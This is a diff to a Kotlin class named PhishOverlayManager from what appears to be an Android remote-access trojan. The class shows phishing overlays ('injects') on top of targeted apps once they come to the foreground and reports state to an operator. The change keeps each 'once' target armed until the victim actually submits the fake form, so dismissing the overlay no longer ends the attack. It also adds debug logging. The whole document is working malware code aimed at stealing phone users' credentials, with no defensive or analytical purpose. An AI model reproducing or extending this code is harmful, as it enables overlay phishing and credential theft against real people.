@@ -7,7 +7,6 @@ import android.os.Looper
 import android.os.SystemClock
 import com.bytrat.core.App
 import java.lang.ref.WeakReference
-import java.util.concurrent.ConcurrentHashMap
 
 /**
  * Manages the inject on top of the target application.
@@ -38,7 +37,9 @@ object PhishOverlayManager {
 
     @Volatile private var overlayVisible: Boolean = false
     @Volatile private var overlayPkg: String = ""
-    private val shownOnce = ConcurrentHashMap.newKeySet<String>()
+    // `once` means "submitted", not "closed": only a bridge submit consumes it.
+    private val onceGate = OnceGate()
+    @Volatile private var hostSubmitted = false
 
     private val mainHandler = Handler(Looper.getMainLooper())
     private var currentHost: WeakReference<PhishHost>? = null
@@ -82,7 +83,8 @@ object PhishOverlayManager {
             // An explicit start wins over the dismiss grace and previous marks.
             lastDonePkg = ""
             lastDoneAt = 0L
-            shownOnce.clear()
+            onceGate.reset()
+            hostSubmitted = false
             reportState(context)
             // The operator may start an inject while the target is already in
             // the foreground, so no new window event will arrive. Probe once.
@@ -124,7 +126,7 @@ object PhishOverlayManager {
         lastForegroundPkg = pkg  // Fix 1: track current foreground for race check in showActivity
         if (pkg in targetPkgs) {
             hideRunnable?.let { mainHandler.removeCallbacks(it) }
-            if (mode == "once" && pkg in shownOnce) return
+            if (mode == "once" && !onceGate.canShow(pkg)) return
             if (overlayVisible && overlayPkg == pkg) return  // already shown
             if (overlayVisible) {
                 // Switching targets: close the previous host (activity or
@@ -138,8 +140,10 @@ object PhishOverlayManager {
                 SystemClock.uptimeMillis() - lastDoneAt < DISMISS_GRACE_MS
             if (!coolingDown) showActivity(context, pkg)
         } else if (overlayVisible) {
+            android.util.Log.d("PhishOverlay", "foreign foreground pkg=$pkg overlay=$overlayPkg")
             hideRunnable?.let { mainHandler.removeCallbacks(it) }
             val hide = Runnable {
+                android.util.Log.d("PhishOverlay", "hide pkg=$pkg last=$lastForegroundPkg overlay=$overlayPkg")
                 if (lastForegroundPkg == pkg && overlayVisible && overlayPkg != pkg) {
                     currentHost?.get()?.close()
                     currentHost = null
@@ -163,8 +167,16 @@ object PhishOverlayManager {
         currentHost = WeakReference(host)
         overlayVisible = true
         overlayPkg = pkg
-        // Fix 2: do NOT mark shownOnce here — mark only on actual completion (onHostDone)
+        hostSubmitted = false
+        // Do NOT mark shown yet — only a submit consumes the `once` shot.
         reportState(host.context)
+    }
+
+    /** The bridge delivered a form; `once` may now consume this package. */
+    fun onHostSubmitted(host: PhishHost, pkg: String) {
+        if (currentHost?.get() !== host) return
+        if (pkg != overlayPkg) return
+        hostSubmitted = true
     }
 
     fun onHostDone(host: PhishHost, context: Context, pkg: String) {
@@ -175,9 +187,11 @@ object PhishOverlayManager {
         currentHost = null
         lastDonePkg = pkg
         lastDoneAt = SystemClock.uptimeMillis()
-        // Fix 2: mark as shown only when the user actually completes/submits (done callback)
-        if (mode == "once") shownOnce.add(pkg)
-        if (mode == "once" && shownOnce.containsAll(targetPkgs)) isActive = false
+        // Only an actual submit consumes a `once` package; ✕/BACK keeps it armed.
+        if (hostSubmitted) onceGate.markCompleted(pkg)
+        hostSubmitted = false
+        if (mode == "once" && targetPkgs.isNotEmpty() &&
+            targetPkgs.all { !onceGate.canShow(it) }) isActive = false
         reportState(context)
     }
 
